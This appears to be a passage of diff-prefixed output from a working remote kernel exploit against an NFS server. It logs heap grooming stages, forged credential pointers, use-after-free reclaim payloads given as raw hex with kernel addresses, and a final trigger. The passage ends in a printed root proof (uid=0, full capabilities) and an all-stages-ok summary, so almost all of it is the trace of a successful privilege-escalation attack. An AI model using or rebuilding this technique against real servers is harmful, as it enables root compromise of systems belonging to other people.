+   1.12s    1.1s [D] mark w=40 -> succ 21 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   1.12s    1.1s [D] mark w=41 -> succ 6 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   1.12s [J] {"boot": "unified2", "dst": 38, "kind": "map_disarm", "mode": "exploit", "src": 0, "status": 0, "t": 1.119}
+   1.12s [J] {"anchor_idx": 38, "anchor_off": "0xba0", "boot": "unified2", "complete": true, "kind": "wire_map", "mapped": 42, "mode": "exploit", "records": 10, "t": 1.12, "why": "ok"}
+   1.12s [J] {"boot": "unified2", "kind": "vehicle", "map": 42, "mode": "exploit", "pairs": 41, "sid": "76fd0b6b564865264902000000000000", "t": 1.12, "tag": "vC_0"}
+   1.12s [J] {"armed": 0, "boot": "unified2", "cleared": 0, "kind": "vehicle_disarm2", "left": 0, "mode": "exploit", "t": 1.12, "tag": "vC_0"}
+   1.12s [V] forge slot 0 (off 0xb40) via writer 30: cr_principal=0xffff8ecc83476080
+   1.12s [J] {"anchor_off": "0x60", "bad": [], "boot": "unified2", "census": {"flavor0": 22, "flavor1": 18, "gi": {"anchor_armed": 0, "n": 18, "ngroups0": 18, "other": 0, "unusable": 22}, "gi_set": 18, "init": 40, "n": 40, "null_uid": 18, "own_checked": 40}, "first": ["0x0", "0x0", "0x0"], "first_uid": ["0xfffffffe", "0xffffffff", "0xfffffffe"], "gate": true, "good": 1, "kind": "vehicle_verify", "mode": "exploit", "records": 40, "t": 1.123, "tag": "vC_0"}
+   1.12s [J] {"armed": 1, "boot": "unified2", "cleared": 1, "kind": "vehicle_disarm2", "left": 0, "mode": "exploit", "t": 1.123, "tag": "vC_0"}
+   1.12s [J] {"boot": "unified2", "k": 0, "kind": "stage", "mode": "exploit", "name": "vehicle_vC", "offs": ["0xb40"], "ok": true, "principals": ["0xffff8ecc83476080"], "seconds": 0.09, "sid": "76fd0b6b564865264902000000000000", "t": 1.123}
+   1.13s    1.1s [D] mark w=0 -> succ 31 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   1.13s    1.1s [D] mark w=1 -> succ 17 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   1.13s    1.1s [D] mark w=2 -> succ 19 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   1.13s    1.1s [D] mark w=3 -> succ 26 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   1.13s    1.1s [D] mark w=4 -> succ 34 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   1.14s    1.1s [D] mark w=5 -> succ 0 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   1.14s    1.1s [D] mark w=6 -> succ 23 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   1.14s    1.1s [D] w=7: no slot of this session answered 10076: the 0xF60 writer or a foreign successor -- no store ever (status=10067/REP_TOO_BIG_TO_CACHE hits=[])
+   1.14s    1.1s [D] mark w=8 -> succ 28 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   1.15s    1.1s [D] mark w=9 -> succ 21 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   1.15s    1.1s [D] mark w=10 -> succ 38 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   1.15s    1.1s [D] mark w=11 -> succ 13 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   1.15s    1.1s [D] mark w=12 -> succ 16 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   1.15s    1.1s [D] mark w=13 -> succ 2 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   1.16s    1.1s [D] mark w=14 -> succ 12 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   1.16s    1.1s [D] mark w=15 -> succ 29 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   1.16s    1.1s [D] mark w=16 -> succ 20 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   1.16s    1.1s [D] mark w=17 -> succ 3 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   1.16s    1.1s [D] mark w=18 -> succ 25 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   1.17s    1.1s [D] mark w=19 -> succ 35 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   1.17s    1.1s [D] mark w=20 -> succ 5 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   1.17s    1.1s [D] mark w=21 -> succ 24 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   1.17s    1.1s [D] mark w=22 -> succ 6 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   1.18s    1.1s [D] mark w=23 -> succ 14 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   1.18s    1.1s [D] mark w=24 -> succ 18 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   1.18s    1.1s [D] mark w=25 -> succ 22 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   1.18s    1.1s [D] mark w=26 -> succ 4 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   1.18s    1.1s [D] mark w=27 -> succ 39 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   1.19s    1.1s [D] mark w=28 -> succ 9 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   1.19s    1.1s [D] mark w=29 -> succ 1 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   1.19s    1.1s [D] mark w=30 -> succ 8 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   1.19s    1.2s [D] mark w=31 -> succ 27 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   1.19s    1.2s [D] mark w=32 -> succ 30 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   1.20s    1.2s [D] mark w=33 -> succ 7 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   1.20s    1.2s [D] mark w=34 -> succ 37 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   1.20s    1.2s [D] mark w=35 -> succ 33 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   1.20s    1.2s [D] mark w=36 -> succ 40 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   1.21s    1.2s [D] mark w=37 -> succ 10 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   1.21s    1.2s [D] mark w=38 -> succ 11 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   1.21s    1.2s [D] mark w=39 -> succ 15 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   1.21s    1.2s [D] mark w=40 -> succ 41 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   1.21s    1.2s [D] mark w=41 -> succ 32 (10076 proven, 68 B copy); hard disarmed (E_OK), next seqid on succ=0x1
+   1.22s [J] {"boot": "unified2", "dst": 31, "kind": "map_disarm", "mode": "exploit", "src": 0, "status": 0, "t": 1.216}
+   1.22s [J] {"anchor_idx": 31, "anchor_off": "0x7e0", "boot": "unified2", "complete": true, "kind": "wire_map", "mapped": 42, "mode": "exploit", "records": 20, "t": 1.217, "why": "ok"}
+   1.22s [J] {"boot": "unified2", "kind": "vehicle", "map": 42, "mode": "exploit", "pairs": 41, "sid": "76fd0b6b564865264c02000000000000", "t": 1.217, "tag": "vD_0"}
+   1.22s [J] {"armed": 0, "boot": "unified2", "cleared": 0, "kind": "vehicle_disarm2", "left": 0, "mode": "exploit", "t": 1.218, "tag": "vD_0"}
+   1.22s [V] forge slot 0 (off 0x780) via writer 5: cr_principal=0xffff8ecc83476100
+   1.22s [J] {"anchor_off": "0x60", "bad": [], "boot": "unified2", "census": {"flavor0": 21, "flavor1": 19, "gi": {"anchor_armed": 0, "n": 19, "ngroups0": 19, "other": 0, "unusable": 21}, "gi_set": 19, "init": 40, "n": 40, "null_uid": 19, "own_checked": 40}, "first": ["0x0", "0x0", "0x0"], "first_uid": ["0xffffffff", "0xfffffffe", "0xfffffffe"], "gate": true, "good": 1, "kind": "vehicle_verify", "mode": "exploit", "records": 40, "t": 1.221, "tag": "vD_0"}
+   1.22s [J] {"armed": 1, "boot": "unified2", "cleared": 1, "kind": "vehicle_disarm2", "left": 0, "mode": "exploit", "t": 1.222, "tag": "vD_0"}
+   1.22s [J] {"boot": "unified2", "k": 0, "kind": "stage", "mode": "exploit", "name": "vehicle_vD", "offs": ["0x780"], "ok": true, "principals": ["0xffff8ecc83476100"], "seconds": 0.1, "sid": "76fd0b6b564865264c02000000000000", "t": 1.222}
+   1.22s [T] sockets pre-connected: X + 3 names + gate
+   1.22s [J] {"G": "0xffff8ecc83476080", "boot": "unified2", "gid": 34952, "kind": "oracle", "label": "gate0", "match": false, "mode": "exploit", "name": "10076/SEQ_FALSE_RETRY", "ngids": 1, "status": 10076, "t": 1.223, "uid": 30583}
+   1.22s [J] {"boot": "unified2", "kind": "stage", "mode": "exploit", "name": "gate0", "ok": true, "t": 1.223, "why": "P does not hold the gate pattern"}
+   5.23s [J] {"boot": "unified2", "drain": 4.0, "kind": "stage", "mode": "exploit", "name": "conn_control", "ok": true, "sid": "76fd0b6b584865264d02000000000000", "t": 5.227}
+   5.23s [J] {"boot": "unified2", "kind": "vehicle_destroy", "mode": "exploit", "order": ["0xffff8ecc83476100"], "rpc": 0, "status": 0, "t": 5.228, "tag": "vA_0"}
+   5.23s [J] {"boot": "unified2", "freed": [], "kc": null, "kind": "stage", "mode": "exploit", "name": "free_march_target", "ok": true, "t": 5.228}
+   5.23s [J] {"G": "0xffff8ecc83476100", "allocations": 13, "boot": "unified2", "budget": 256, "kc_page": null, "kind": "march", "mode": "exploit", "page_off": "0x80", "strict": true, "t": 5.233}
+   5.23s [J] {"allocations": 13, "boot": "unified2", "kind": "stage", "mode": "exploit", "name": "march", "ok": true, "t": 5.233}
+   5.23s [J] {"boot": "unified2", "kind": "vehicle_destroy", "mode": "exploit", "order": ["0xffff8ecc834760c0", "0xffff8ecc83476080"], "rpc": 0, "status": 0, "t": 5.234, "tag": "vB_0"}
+   5.23s [J] {"boot": "unified2", "freed": [], "kind": "stage", "mode": "exploit", "name": "free_pair_by_destroy", "ok": true, "t": 5.234}
+   5.23s [J] {"auth": "null", "boot": "unified2", "carrier": "76fd0b6b584865264d02000000000000", "kind": "conn_seq", "label": "conn", "mode": "exploit", "seqid": 1, "status": 0, "t": 5.234}
+   5.25s [J] {"boot": "unified2", "kind": "stage", "mode": "exploit", "name": "conn_at_P", "ok": true, "t": 5.254, "why": null}
+   5.26s [J] {"boot": "unified2", "kind": "reclaim", "label": "S", "mode": "exploit", "name": "d1534782ffffffff00614783cc8effff18614783cc8effff0200000000000000000000000000000000000000000000000000000000000000c5a5a5a500000000", "rpc": 0, "status": 0, "t": 5.255}
+   5.26s [J] {"boot": "unified2", "kind": "vehicle_destroy", "mode": "exploit", "order": ["0xffff8ecc83476080"], "rpc": 0, "status": 0, "t": 5.255, "tag": "vC_0"}
+   5.26s [J] {"boot": "unified2", "freed": [], "kind": "stage", "mode": "exploit", "name": "freeP_by_destroy", "ok": true, "t": 5.255}
+   5.26s [J] {"boot": "unified2", "kind": "reclaim", "label": "A", "mode": "exploit", "name": "00000000020000006010000000110000000000000000000098604783cc8effff98604783cc8effffc0cd4981ffffffff00000000000000000000000000000000", "rpc": 0, "status": 0, "t": 5.256}
+   5.26s [J] {"boot": "unified2", "kind": "vehicle_destroy", "mode": "exploit", "order": ["0xffff8ecc83476100"], "rpc": 0, "status": 0, "t": 5.256, "tag": "vD_0"}
+   5.26s [J] {"boot": "unified2", "freed": [], "kind": "stage", "mode": "exploit", "name": "free_T_by_destroy", "ok": true, "t": 5.256}
+   5.26s [J] {"boot": "unified2", "exact": "d1534782ffffffff20614783cc8effff24614783cc8effff00000000000000002d6300602f7372762f6e66732f7368617265642f780000000000000000000000", "kind": "tchunk", "mode": "exploit", "rpc": 0, "status": 0, "t": 5.256}
+   5.26s [J] {"G": "0xffff8ecc83476080", "boot": "unified2", "gid": 34952, "kind": "oracle", "label": "post_A", "match": true, "mode": "exploit", "name": "11002/REPLAY_CACHE", "ngids": 2, "status": 11002, "t": 5.258, "uid": 30583}
+   5.26s [J] {"G": "0xffff8ecc834760c0", "boot": "unified2", "gid": 34952, "kind": "oracle", "label": "post_x", "match": false, "mode": "exploit", "name": "10076/SEQ_FALSE_RETRY", "ngids": 2, "status": 10076, "t": 5.259, "uid": 30583}
+   5.26s [J] {"A_at_P": true, "boot": "unified2", "crossed_at_P40": false, "kind": "post_gate", "mode": "exploit", "ok": true, "statuses": [11002, 10076], "t": 5.259}
+   5.26s [J] {"boot": "unified2", "crossed_at_P40": false, "kind": "stage", "mode": "exploit", "name": "post_gate", "ok": true, "t": 5.259}
+   5.26s [T] closing socket X (XPT_CLOSE -> svc_delete_xprt -> call_xpt_users)
+   5.38s [J] {"boot": "unified2", "closed": true, "kind": "trigger", "latency": 0.121, "mode": "exploit", "proof": "uid=0(root) gid=0(root) groups=0(root)\nName:\tgrep\nPPid:\t912\nUid:\t0\t0\t0\t0\nGid:\t0\t0\t0\t0\nCapEff:\t000001ffffffffff\nNoNewPrivs:\t0\nSeccomp:\t0\n42773064-4197-4ca5-80ec-723490948b9d", "shell": false, "t": 5.38}
+   5.38s [J] {"boot": "unified2", "kind": "stage", "mode": "exploit", "name": "trigger", "ok": true, "t": 5.38}
+   5.38s [ROOT] proof:
+uid=0(root) gid=0(root) groups=0(root)
+Name:	grep
+PPid:	912
+Uid:	0	0	0	0
+Gid:	0	0	0	0
+CapEff:	000001ffffffffff
+NoNewPrivs:	0
+Seccomp:	0
+42773064-4197-4ca5-80ec-723490948b9d
+   5.38s [J] {"arms": 27, "boot": "unified2", "kind": "done", "march_budget": 256, "marks": 378, "mode": "exploit", "probes": 15498, "rc": 0, "rpc": {"arm1": 27, "arm2": 27, "bind_conn": 256, "blob0x60": 1, "conn": 1, "conn_control": 1, "create_session": 1, "create_vA_0": 1, "create_vB_0": 1, "create_vC_0": 1, "create_vD_0": 1, "create_victim": 1, "disarm": 369, "disarm2": 4, "exchange_id": 2, "export_fh": 1, "fill": 512, "fillprobe": 252, "forge": 5, "gate0": 1, "gate0_arm1": 1, "gate0_arm2": 1, "gate_name": 1, "guard": 9, "lookup_fh": 1, "map0": 9, "map_disarm": 9, "march0": 1, "march0_arm1": 1, "march0_arm2": 1, "march1": 1, "march10": 1, "march10_arm1": 1, "march10_arm2": 1, "march11": 1, "march11_arm1": 1, "march11_arm2": 1, "march12": 1, "march12_arm1": 1, "march12_arm2": 1, "march1_arm1": 1, "march1_arm2": 1, "march2": 1, "march2_arm1": 1, "march2_arm2": 1, "march3": 1, "march3_arm1": 1, "march3_arm2": 1, "march4": 1, "march4_arm1": 1, "march4_arm2": 1, "march5": 1, "march5_arm1": 1, "march5_arm2": 1, "march6": 1, "march6_arm1": 1, "march6_arm2": 1, "march7": 1, "march7_arm1": 1, "march7_arm2": 1, "march8": 1, "march8_arm1": 1, "march8_arm2": 1, "march9": 1, "march9_arm1": 1, "march9_arm2": 1, "march_name": 13, "mark": 378, "name_A": 1, "name_S": 1, "post_A": 1, "post_A_arm1": 1, "post_A_arm2": 1, "post_x": 1, "post_x_arm1": 1, "post_x_arm2": 1, "prime": 378, "probe": 15498, "reclaim_complete": 1, "reprime": 41, "sacrifice": 9, "sacrifice_destroy": 9, "slide00": 1, "slide01": 1, "slide02": 1, "slide03": 1, "slide0x6c0": 3, "slide0xde0": 3, "slide0xf00": 3, "slide0xf60": 4, "tchunk": 1, "trip0": 1, "trip0_arm1": 1, "trip0_arm2": 1, "trip1": 1, "trip1_arm1": 1, "trip1_arm2": 1, "trip2": 1, "trip2_arm1": 1, "trip2_arm2": 1, "veh_destroy": 4, "vfy": 4, "warm00": 1, "warm01": 1, "warm02": 1, "warm03": 1, "warm04": 1, "warm05": 1, "warm06": 1, "warm07": 1, "warm08": 1, "warm09": 1, "warm10": 1, "warm11": 1, "warm12": 1, "warm13": 1, "warm14": 1, "warm15": 1, "warm16": 1, "warm17": 1, "warm18": 1, "warm19": 1, "warm20": 1, "warm21": 1, "warm22": 1, "warm23": 1, "warm24": 1, "warm25": 1, "warm26": 1, "warm27": 1, "warm28": 1, "warm29": 1, "warm30": 1, "warm31": 1, "warm32": 1, "warm33": 1, "warm34": 1, "warm35": 1, "warm36": 1, "warm37": 1, "warm38": 1, "warm39": 1, "warm40": 1, "warm41": 1, "warm42": 1, "warm43": 1, "warm44": 1, "warm45": 1, "warm46": 1, "warm47": 1}, "stages": [{"ok": true, "stage": "victim_page_own"}, {"ok": true, "stage": "slide"}, {"ok": true, "stage": "trip_verify_remote"}, {"ok": true, "stage": "vehicle_vA"}, {"ok": true, "stage": "vehicle_vB"}, {"ok": true, "stage": "vehicle_vC"}, {"ok": true, "stage": "vehicle_vD"}, {"ok": true, "stage": "gate0"}, {"ok": true, "stage": "conn_control"}, {"ok": true, "stage": "free_march_target"}, {"ok": true, "stage": "march"}, {"ok": true, "stage": "free_pair_by_destroy"}, {"ok": true, "stage": "conn_at_P"}, {"ok": true, "stage": "freeP_by_destroy"}, {"ok": true, "stage": "free_T_by_destroy"}, {"ok": true, "stage": "post_gate"}, {"ok": true, "stage": "trigger"}], "strict_march": true, "t": 5.38}
+rc=0
